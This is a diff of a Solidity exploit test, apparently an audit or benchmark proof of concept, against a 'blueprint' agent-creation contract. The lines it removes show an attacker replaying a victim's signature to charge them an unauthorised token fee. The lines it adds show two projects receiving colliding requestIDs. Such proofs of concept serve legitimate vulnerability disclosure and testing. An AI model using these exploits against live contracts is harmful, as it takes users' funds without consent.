@@ -4,44 +4,38 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_185_L07_r2 is ExhibitHarness {
+    address internal attacker;
+
+    function _setup() private {
+        attacker = address(0xB0B);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
+        _impact("cond_specific_timing", 1);
 
-        uint256 pk = 0xA11CE;
-        address victim = vm.addr(pk);
-        address attacker = address(0xBEEF);
+        _setup();
 
-        // Admin configures payment token and create-agent cost
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        bytes32 pid1 = bytes32(uint256(0x1111));
+        bytes32 pid2 = bytes32(uint256(0x2222));
+        string memory recParam = "eyJ0eXBlIjoiREEifQ==";
 
-        // Victim holds tokens and approves protocol (normal setup)
-        mockToken.mint(victim, 1000e18);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        // Two distinct projects, same user, same base64RecParam, same block.timestamp.
+        // requestID = keccak256(timestamp, userAddress, base64RecParam, chainid) -- projectId
+        // and serverURL are NOT part of the salt, so the two requestIDs collide.
+        vm.startPrank(attacker);
+        bytes32 req1 = blueprint.createProjectIDAndProposalRequest(pid1, recParam, "https://a.example");
+        bytes32 req2 = blueprint.createProjectIDAndProposalRequest(pid2, recParam, "https://b.example");
+        vm.stopPrank();
 
-        // Register for measurement before any attack funds move
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
+        assertEq(req1, req2, "requestIDs did not collide");
 
-        // Victim signs a deployment-request digest (intending the free
-        // createProjectIDAndDeploymentRequestWithSig path).
-        bytes32 pid = keccak256("project");
-        string memory prop = "base64Proposal";
-        string memory url = "https://server";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+        (, bytes32 stored1,) = blueprint.getProjectInfo(pid1);
+        (, bytes32 stored2,) = blueprint.getProjectInfo(pid2);
+        assertEq(stored1, stored2, "projects do not share the colliding requestID");
+        assertEq(stored1, req1, "stored requestID mismatch");
 
-        // Attacker replays the same signature through createAgentWithTokenWithSig,
-        // which shares the identical digest but charges the signer a fee and
-        // lets the attacker pick an arbitrary privateWorkerAddress.
-        vm.prank(attacker);
-        blueprint.createAgentWithTokenWithSig(pid, prop, attacker, url, address(mockToken), sig);
-
-        // Victim was charged the create-agent fee they never authorized
-        assertEq(mockToken.balanceOf(victim), 900e18, "victim should have lost fee");
+        // Two distinct proposal requests were counted but only one unique requestID exists.
+        assertEq(blueprint.totalProposalRequest(), 2, "totalProposalRequest mismatch");
     }
 }
